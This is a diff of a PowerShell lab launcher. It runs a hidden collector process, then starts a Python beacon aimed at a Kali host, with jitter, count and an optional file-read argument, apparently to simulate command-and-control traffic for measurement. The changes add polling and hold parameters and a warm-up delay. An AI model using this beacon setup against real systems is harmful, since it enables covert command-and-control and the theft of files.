@@ -13,6 +13,8 @@ param(
     [double]$OverrideInterval = 0,
     [int]$OverrideCount = 0,
     [int]$OverridePort = 0,
+    [int]$PollSec = 2,
+    [double]$Hold = 1.5,
     [switch]$NoCollector
 )
 
@@ -52,9 +54,10 @@ $collectorProc = $null
 if (-not $NoCollector) {
     $collectorProc = Start-Process -FilePath "powershell.exe" -ArgumentList @(
         "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", $collector,
-        "-OutFile", $csv, "-IntervalSec", "2", "-DurationMin", "$durationMin", "-Tag", "$Sample-$Run"
+        "-OutFile", $csv, "-IntervalSec", "$PollSec", "-DurationMin", "$durationMin", "-Tag", "$Sample-$Run"
     ) -PassThru -WindowStyle Hidden
     Write-Host ("[2/3] collector pid={0} -> {1}" -f $collectorProc.Id, $csv)
+    Start-Sleep -Seconds 3   # 预热：等采集器拍下第一张快照再开始发心跳
 } else {
     Write-Host "[2/3] collector skipped (NoCollector)"
 }
@@ -84,7 +87,7 @@ if ($mask) {
 
 Write-Host "[3/3] beacon start"
 $beaconArgs = @($beaconPy, "--host", $KaliHost, "--port", "$port", "--interval", "$interval",
-                "--jitter", "$jitter", "--count", "$count", "--tag", $Sample, "--out", $blog)
+                "--jitter", "$jitter", "--count", "$count", "--tag", $Sample, "--out", $blog, "--hold", "$Hold")
 if ($cfg.ContainsKey("read_file") -and $cfg["read_file"]) { $beaconArgs += @("--read-file", $cfg["read_file"]) }
 & $useExe @beaconArgs
 
